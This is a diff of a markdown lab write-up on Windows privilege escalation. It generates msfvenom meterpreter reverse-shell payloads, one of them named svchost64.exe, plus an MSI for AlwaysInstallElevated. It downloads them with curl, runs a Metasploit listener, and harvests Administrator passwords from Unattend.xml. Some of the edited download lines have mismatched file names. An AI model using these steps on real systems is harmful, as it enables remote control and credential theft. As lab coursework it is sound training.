@@ -53,12 +53,11 @@ Windows IP: 10.0.17.56<br>
 * Not working so will skip (for now)<br>
 
 ## Task 4 - Exploitation
-**Objective:** Create a payload with msfvenom, start a Metasploit listener, and Elevate ‘champuser’ to the SYSTEM context.<br>
 
-### Creating a standalone RAT, Windows Malicious Service, and an MSI payload
+### Creating a regular 64 bit exe for Startup folder as well as a MSI for AlwaysInstallElevated.
 ```
-msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> LPORT=<PORT>-f exe > svchost.exe<br>
-msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> LPORT=<PORT> -f exe-service > missing.exe<br>
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.39 LPORT=4444 -f exe > svchost64.exe
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.39 LPORT=4444 -f msi > elevate.msi
 ```
 IP=Kali's IP<br>
 PORT=your port of choice, probably 4444
@@ -69,24 +68,25 @@ python3 -m http.server 8000
 ```
 WINDOWS:<br>
 ```
-curl.exe http://10.0.17.39:8000/svchost.exe -o svchost.exe
-curl.exe http://10.0.17.39:8000/missing.exe -o missing.exe
+curl.exe http://10.0.17.39:8000/svchost.exe -o svchost64.exe
+curl.exe http://10.0.17.39:8000/missing.exe -o elevate.msi
 ```
-
 Now back on Kali, open msf console:
 ```
 msfconsole -q
 ```
 In the msfconsole:
 ```
+jobs -K 
 use exploit/multi/handler
-set payload windows/meterpreter/reverse_tcp
+set payload windows/x64/meterpreter/reverse_tcp
 set LHOST <IP>
 set LPORT <PORT>
 show options
 exploit -j
 ```
-Then if you want to confirm it's running in the background:
+jobs -K kills any current jobs<br>
+If you want to confirm it's running in the background:
 ```
 jobs
 ```
@@ -97,7 +97,20 @@ You should see something like this:<br>
 ***
 
 ### Exploit 1 - Unattend.xml
+* First find your Unattend.xml file<br>
+* Search through the `C:\Windows\Panther` directory using `dir` 
+   - Eventually you will find `Unattened.xml`<br>
+* Output of `type C:\Windows\Panther\Unattend\Unattended.xml:<br>
+<img width="500" height="441" alt="image" src="https://github.com/user-attachments/assets/34ae4734-aca1-42a3-948b-042d6fa6f8de" /><br>
+* In plaintext you can see Password, AutoLogon, and Administrator
+      - Sometimes you will need to decode in Base64
+* To test these credentials, execute `runas /user:Administrator cmd.exe`
+* Enter the passwords you found and try to login, if successful it will immediately open the terminal.
+* proof of login:<br>
+<img width="293" height="48" alt="image" src="https://github.com/user-attachments/assets/7ab12de6-059c-412f-8c6a-11e3d2255866" /><br>
 
+### Notes
+* My administrator account was not activated so I opened an elevated powershell to activate it with the command `net user Administrator /active:yes`
 ***
 
 ### Exploit 2 - AlwaysInstallElevated
